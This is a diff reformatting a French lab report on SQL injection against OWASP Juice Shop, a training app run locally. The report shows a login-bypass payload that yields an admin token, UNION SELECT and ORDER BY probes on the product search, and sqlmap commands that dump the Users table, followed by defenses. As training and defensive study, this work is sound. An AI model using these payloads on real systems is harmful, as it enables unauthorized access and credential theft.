@@ -1,119 +1,161 @@
-Rapport - Injections SQL sur Juice Shop
+# Rapport  Injections SQL sur OWASP Juice Shop
 
-Contexte
-Application cible : OWASP Juice Shop, accessible en local sur http://127.0.0.1:3001
-Outils utilises : Burp Suite (Proxy et Repeater), navigateur avec DevTools
+**Cible :** `http://127.0.0.1:3001`
+**Outils :** Burp Suite (Proxy, Repeater), navigateur (DevTools), sqlmap
 
-Mission 1 : Bypass d authentification sur le login
+---
 
-Etape 1 - Interception
-Requete normale interceptee dans Burp :
+## Mission 1  Bypass d'authentification sur le login
 
+### 1. Interception
+
+Requête normale capturée dans Burp :
+
+```http
 POST /rest/user/login HTTP/1.1
 Host: 127.0.0.1:3001
 Content-Type: application/json
 
-Corps envoye :
-email = admin@test.com
-password = admin
+{"email":"admin@test.com","password":"admin"}
+```
 
-Champs identifies : email et password, envoyes en JSON.
+Champs identifiés : `email` et `password`, envoyés en JSON.
 
-Etape 2 - Hypothese
-Le backend construit probablement une requete du type :
-SELECT * FROM Users WHERE email = email AND password = password
+### 2. Hypothèse
 
-Etape 3 - Injection dans Repeater
-Email modifie pour neutraliser la verification du mot de passe :
+Le backend construit probablement une requête du type :
 
-email = admin@juice-sh.op'--
-password = anything
+```sql
+SELECT * FROM Users WHERE email = '<email>' AND password = '<password>'
+```
 
-Resultat SQL theorique :
-SELECT * FROM Users WHERE email = admin@juice-sh.op --  AND password = anything
+### 3. Injection dans Repeater
 
-Le double tiret commente la suite de la requete, donc la condition sur le mot de passe est ignoree. Seule la condition sur l email est evaluee.
+```json
+{"email":"admin@juice-sh.op'--","password":"anything"}
+```
 
-Etape 4 - Resultat obtenu
-Reponse HTTP 200 OK avec un token JWT valide.
-Le JWT decode contient :
-id 1
-email admin@juice-sh.op
-role admin
-password (hash MD5)
+Requête SQL résultante :
 
-Comparaison requete normale vs requete modifiee
-Normale : email et password corrects attendus, sinon 401 Unauthorized
-Modifiee : email injecte avec commentaire SQL, password ignore, reponse 200 avec acces admin
+```sql
+SELECT * FROM Users WHERE email = 'admin@juice-sh.op'--' AND password = 'anything'
+```
 
-Etape 5 - Utilisation du token
-Le token JWT recupere a ete utilise pour s authentifier :
-- soit en l injectant dans le localStorage du navigateur via localStorage.setItem('token', ...)
-- soit en l ajoutant comme header Authorization Bearer dans les requetes Burp suivantes
+Le `--` commente la suite de la ligne : la vérification du mot de passe est neutralisée, seule la condition sur l'email compte.
 
-Verification possible via l appel a /rest/user/whoami avec le header Authorization.
+### 4. Résultat obtenu
 
-Captures a conserver
-1. Requete normale (login classique) et sa reponse 401
-2. Requete modifiee (avec l injection dans email) et sa reponse 200 avec le token
-3. Preuve de l acces admin (page administration ou whoami authentifie)
+Réponse `200 OK` avec un token JWT valide. Le JWT décodé contient :
 
+| Champ | Valeur |
+|---|---|
+| `id` | 1 |
+| `email` | admin@juice-sh.op |
+| `role` | admin |
+| `password` | hash MD5 |
 
-Mission 2 : Injection SQL sur la recherche de produits
+### 5. Comparaison requête normale vs requête modifiée
 
-Etape 1 - Localisation de la requete
-Requete identifiee dans Burp (HTTP history, filtre products/search) :
+| | Requête normale | Requête modifiée |
+|---|---|---|
+| Email | `admin@test.com` | `admin@juice-sh.op'--` |
+| Password | `admin` | `anything` (ignoré) |
+| Réponse | `401 Unauthorized` | `200 OK` + token JWT admin |
 
+### 6. Utilisation du token
+
+- Injection dans le navigateur : `localStorage.setItem('token', '<jwt>')` puis reload
+- Ou réutilisation en header dans Burp : `Authorization: Bearer <jwt>`
+- Vérification via `GET /rest/user/whoami` avec ce header
+
+### Captures à conserver
+
+1. Requête normale + réponse `401`
+2. Requête modifiée (email injecté) + réponse `200` avec le token
+3. Preuve d'accès admin (page `/#/administration` ou `whoami`)
+
+---
+
+## Mission 2  Injection SQL sur la recherche de produits
+
+### 1. Localisation de la requête
+
+```http
 GET /rest/products/search?q=pizza HTTP/1.1
 Host: 127.0.0.1:3001
+```
 
-Le parametre q est envoye directement dans une requete SQL cote serveur.
+Le paramètre `q` est inséré directement dans une requête SQL côté serveur.
 
-Etape 2 - Provocation d une erreur controlee
-Test avec une apostrophe simple :
-q = xyz'
+### 2. Provocation d'une erreur contrôlée
 
-Resultat : reponse 200 avec data vide, pas d erreur visible directement avec une simple apostrophe seule.
+**Test 1**  apostrophe simple :
+```
+q=xyz'
+```
+→ `200 OK`, `data: []` (pas d'erreur visible directement)
 
-Test avec fermeture des parentheses et UNION SELECT a 9 colonnes :
-q = xyz')) UNION SELECT 1,2,3,4,5,6,7,8,9-- -
+**Test 2**  fermeture des parenthèses + `UNION SELECT` à 9 colonnes :
+```
+q=xyz')) UNION SELECT 1,2,3,4,5,6,7,8,9-- -
+```
+→ `500 Internal Server Error`
 
-Resultat : erreur 500 SQLITE_ERROR, message :
-SELECTs to the left and right of UNION do not have the same number of result columns
+```json
+{
+  "error": {
+    "message": "SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same number of result columns",
+    "sql": "SELECT * FROM Products WHERE ((name LIKE '%xyz')) UNION SELECT 1,2,3,4,5,6,7,8,9-- -%' OR description LIKE '%xyz')) UNION SELECT 1,2,3,4,5,6,7,8,9-- -%') AND deletedAt IS NULL) ORDER BY name"
+  }
+}
+```
 
-Cette erreur confirme l injection et revele meme la requete SQL complete construite par le serveur :
-SELECT * FROM Products WHERE ((name LIKE '%xyz')) UNION SELECT 1,2,3,4,5,6,7,8,9-- -%' OR description LIKE '%xyz')) UNION SELECT 1,2,3,4,5,6,7,8,9-- -%') AND deletedAt IS NULL) ORDER BY name
+Cette erreur confirme l'injection et révèle la structure exacte de la requête : clause `WHERE` avec deux parenthèses imbriquées et deux conditions `LIKE` (`name` et `description`), d'où la nécessité de fermer ces parenthèses (`'))`) avant d'injecter le `UNION SELECT`.
 
-On voit que la clause WHERE utilise deux parentheses imbriquees et deux conditions LIKE (name et description), d ou la necessite de fermer ces parentheses avant d injecter le UNION SELECT.
+### 3. Détermination du nombre exact de colonnes *(en cours)*
 
-Etape 3 - Determination du nombre exact de colonnes (en cours)
-Methode retenue : ORDER BY par dichotomie
-q = xyz')) ORDER BY N-- -
-en faisant varier N jusqu a obtenir une erreur de type ORDER BY term out of range.
-Le dernier N qui fonctionne correspond au nombre exact de colonnes de la requete.
+Méthode retenue : `ORDER BY` par dichotomie.
 
-Prochaine etape : tester ORDER BY 1, 5, 9, 12 pour encadrer la valeur exacte, puis construire le UNION SELECT final avec le bon nombre de colonnes pour faire apparaitre des donnees choisies, par exemple email et password de la table Users a la place de deux colonnes texte (name et description).
+```
+q=xyz')) ORDER BY N-- -
+```
 
-Etape 4 - Verification avec sqlmap (a faire)
-Commande de base :
-sqlmap -u http://127.0.0.1:3001/rest/products/search?q=pizza -p q --batch --dbms=sqlite
+En faisant varier `N`, le dernier qui fonctionne (pas d'erreur) donne le nombre exact de colonnes. 9 n'est visiblement pas le bon nombre.
 
-Pour dumper directement la table Users une fois l injection confirmee :
-sqlmap -u http://127.0.0.1:3001/rest/products/search?q=pizza -p q --batch --dbms=sqlite --dump -T Users
+**Prochaine étape :** tester `ORDER BY 1`, `5`, `9`, `12` pour encadrer la valeur, puis construire le `UNION SELECT` final avec le bon nombre, en plaçant `email` et `password` de la table `Users` dans deux colonnes affichées comme texte (ex: `name` et `description`).
 
-Objectif de la comparaison : verifier que sqlmap retrouve le meme type d injection (UNION based) et le meme nombre de colonnes que le raisonnement manuel. sqlmap automatise et accelere la dichotomie mais ne fait rien de plus que ce qui a ete fait a la main.
+### 4. Vérification avec sqlmap *(à faire)*
 
+```bash
+sqlmap -u "http://127.0.0.1:3001/rest/products/search?q=pizza" -p q --batch --dbms=sqlite
+```
 
-Defenses identifiees
+Pour dumper directement la table `Users` une fois l'injection confirmée :
 
-Defense 1 - Corrige la faille
-Requetes parametrees (prepared statements). L entree utilisateur ne doit jamais etre concatenee directement dans la chaine SQL. Avec un ORM comme Sequelize, utiliser les mecanismes natifs de parametrage (bindings, Op.like avec valeur liee) plutot que de construire la requete en assemblant des chaines de caracteres. Cela empeche structurellement l attaquant de modifier la structure de la requete, quelle que soit l entree fournie.
+```bash
+sqlmap -u "http://127.0.0.1:3001/rest/products/search?q=pizza" -p q --batch --dbms=sqlite --dump -T Users
+```
 
-Defense 2 - Limite l impact si la premiere defense cede
-Principe du moindre privilege sur le compte de connexion a la base de donnees utilise par l application. Ce compte ne devrait avoir acces qu aux tables et operations strictement necessaires au fonctionnement de la fonctionnalite concernee (par exemple uniquement SELECT sur la table Products pour l endpoint de recherche), sans acces aux tables sensibles comme Users ou a des operations de modification ou suppression. Ainsi, meme si une injection reussit techniquement, la surface d impact reste limitee.
+**Objectif :** vérifier que sqlmap retrouve le même type d'injection (UNION-based) et le même nombre de colonnes que le raisonnement manuel. sqlmap automatise la dichotomie mais n'ajoute rien de plus que ce qui a été fait à la main.
 
-Remarque complementaire
-Les messages d erreur SQL affiches en clair (comme observe ici avec le message SQLITE_ERROR complet et la requete SQL exposee) facilitent grandement le travail de l attaquant, notamment pour determiner le nombre de colonnes. En production, ces messages devraient etre generiques, sans revéler la structure de la requete.
+---
 
-Conclusion partielle
-Raisonnement manuel permettant d expliquer precisement chaque etape de l injection, de la confirmation de la faille jusqu a la construction du payload UNION. L etape de determination finale du nombre de colonnes et l extraction effective d une donnee choisie restent a finaliser, suivies de la comparaison avec la sortie de sqlmap.
+## Défenses identifiées
+
+### Défense 1  corrige la faille
+
+**Requêtes paramétrées (prepared statements).** L'entrée utilisateur ne doit jamais être concaténée directement dans la chaîne SQL. Avec un ORM comme Sequelize, utiliser les mécanismes natifs de paramétrage (bindings, `Op.like` avec valeur liée) plutôt que de construire la requête par concaténation de chaînes. Cela empêche structurellement l'attaquant de modifier la structure de la requête, quelle que soit l'entrée fournie.
+
+### Défense 2  limite l'impact si la première cède
+
+**Principe du moindre privilège** sur le compte de connexion à la base utilisé par l'application. Ce compte ne devrait avoir accès qu'aux tables et opérations strictement nécessaires (ex: `SELECT` uniquement sur `Products` pour l'endpoint de recherche), sans accès aux tables sensibles comme `Users` ni aux opérations de modification/suppression. Même si une injection réussit techniquement, la surface d'impact reste limitée.
+
+### Remarque complémentaire
+
+Les messages d'erreur SQL affichés en clair (comme observé ici, avec le message `SQLITE_ERROR` complet et la requête SQL exposée) facilitent grandement le travail de l'attaquant, notamment pour déduire le nombre de colonnes. En production, ces messages devraient être génériques et ne jamais révéler la structure interne de la requête.
+
+---
+
+## Conclusion partielle
+
+Le raisonnement manuel permet d'expliquer précisément chaque étape de l'injection, de la confirmation de la faille jusqu'à la construction du payload `UNION`. Reste à finaliser : la détermination exacte du nombre de colonnes, l'extraction effective d'une donnée choisie, puis la comparaison avec la sortie de sqlmap.
